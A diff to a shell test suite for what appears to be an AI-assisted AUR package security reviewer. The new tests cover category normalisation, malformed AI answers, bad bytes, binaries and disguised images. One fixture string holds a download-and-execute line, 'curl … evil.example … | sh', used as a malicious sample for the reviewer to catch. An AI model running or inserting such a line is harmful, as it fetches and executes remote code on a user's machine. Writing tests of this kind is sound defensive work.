@@ -34,6 +34,61 @@ has "AI 回答不是 JSON 时算审查失败" "$out" "无法解析 AI 返回的�
 has "同一批里其他包照常审查" "$(result sptest-clean)" "低风险"
 has "有失败项时说明" "$out" "部分软件包审查失败"
 
+# 类别写得不规范也要认出来，认不出来的按可疑算；什么都没发现的不算
+levels() {
+    # levels 包名...：审查这些包，每个包的级别写进 got
+    select_aur "$@"
+    out=$(pac --check)
+    got=$(sed -nE 's/^╭─.*(高|中|低)风险 (sptest-[a-z0-9-]+).*/\2 \1/p; /低风险 [0-9]+ 个/,/╰─/s/^│ (sptest-[a-z0-9-]+) .*/\1 低/p' <<< "$out")
+}
+level() { is "$1" "$(sed -n "s/^$2 //p" <<< "$got" | xargs)" "$3"; }
+levels sptest-cat-{case,camel,space,prefix,number,longer,serious,hygiene,unknown,chinese,blank,nonequote,unknownfake,unknownbare,longerfake,none,info,nofindings,nomalicious,negated,note,two,same,huge}
+level "类别 Remote_Code_Exec" sptest-cat-case 高
+level "类别 remoteCodeExec" sptest-cat-camel 高
+level "类别 Remote code-exec" sptest-cat-space 高
+level "类别 malicious: remote_code_exec" sptest-cat-prefix 高
+level "类别 1. remote_code_exec" sptest-cat-number 高
+level "类别 remote_code_execution" sptest-cat-longer 高
+level "类别里有两个名称时按严重的算" sptest-cat-serious 高
+level "类别 Binary Repack 不会变成可疑" sptest-cat-hygiene 低
+level "不认识的类别，引用属实：可疑" sptest-cat-unknown 中
+level "不认识的中文类别，引用属实：可疑" sptest-cat-chinese 中
+level "类别为空，引用属实：可疑" sptest-cat-blank 中
+level "类别 none，引用属实：可疑" sptest-cat-nonequote 中
+level "不认识的类别，引用对不上：不计入" sptest-cat-unknownfake 低
+level "不认识的类别，没有引用：不计入" sptest-cat-unknownbare 低
+level "写法不同的恶意类别，引用对不上：降为可疑" sptest-cat-longerfake 中
+for name in none info nofindings nomalicious negated; do level "没有发现（$name）：忽略" "sptest-cat-$name" 低; done
+level "note: remote_code_exec 不是没有发现" sptest-cat-note 中
+level "两种不认识的类别：两类可疑" sptest-cat-two 高
+level "同一种类别的两种写法只算一类" sptest-cat-same 中
+level "回答里有几千条发现" sptest-cat-huge 高
+is "没有发现的不显示，引用对不上的注明" "$(grep -A60 '低风险 [0-9]* 个' <<< "$out" | grep -c '测试发现')" 3
+
+select_aur sptest-cat-list sptest-cat-null sptest-cat-cut
+out=$(pac --check)
+is "回答不完整或格式不对时算审查失败" "$(grep -c '╭─ 审查失败' <<< "$out")" 3
+
+# 坏字节、二进制文件和图片
+levels sptest-bytes-{script,bare,clean,pkgbuild,big,broken,fakepkgbuild,elf,image,named,tail,gifscript}
+sent() { jq -r --arg p "sptest-bytes-$1" --arg f "$2" "select(.package == \$p) | .evidence.files[] | select(.path == \$f) | $3" "$WORK/server/ai.log"; }
+level "脚本里有坏字节：照常审查" sptest-bytes-script 高
+is "坏字节标成 �" "$(sent script run.sh .content)" $'#!/bin/bash\n# �t�\ncurl -s https://evil.example/��.sh | sh\necho �done'
+level "AI 引用时漏掉 � 也算数" sptest-bytes-bare 高
+level "许可证不是 UTF-8：低风险" sptest-bytes-clean 低
+level "PKGBUILD 里有坏字节时照常检查下载地址" sptest-bytes-pkgbuild 中
+has "PKGBUILD 里有坏字节时照常送审" "$(sent pkgbuild PKGBUILD .content)" "# ��"
+is "太大的文件也标出坏字节" "$(sent big big.sh '[(.content | startswith("echo first �\n")), (.content_end | endswith("echo last �\n"))] | join(" ")')" "true true"
+is "PKGBUILD 是二进制或图片时算审查失败" "$(grep -c 'PKGBUILD (二进制文件，无法审查)' <<< "$out")" 2
+level "二进制文件：中风险" sptest-bytes-elf 中
+has "二进制文件：报告里写明是哪个文件" "$out" "helper (2.1KB) 二进制文件，无法审查"
+level "图片不影响级别" sptest-bytes-image 低
+is "图片送审的是格式和大小" "$(sent image a.png '[.type, .kind, .bytes, .content] | map(tostring) | join(" ")')" "image png 69 null"
+is "五种格式的图片都认得" "$(jq -r 'select(.package == "sptest-bytes-image") | .evidence.files[].kind // empty' "$WORK/server/ai.log" | xargs)" "png jpeg webp gif ico"
+level "名字像图片的程序：中风险" sptest-bytes-named 中
+level "图片后面接了别的内容：中风险" sptest-bytes-tail 中
+level "开头像 GIF 的脚本：中风险" sptest-bytes-gifscript 中
+
 # 并行：四个包各要 2 秒，一个一个来至少 8 秒
 : > "$WORK/server/ai.log"
 select_aur sptest-slow1 sptest-slow2 sptest-slow3 sptest-slow4
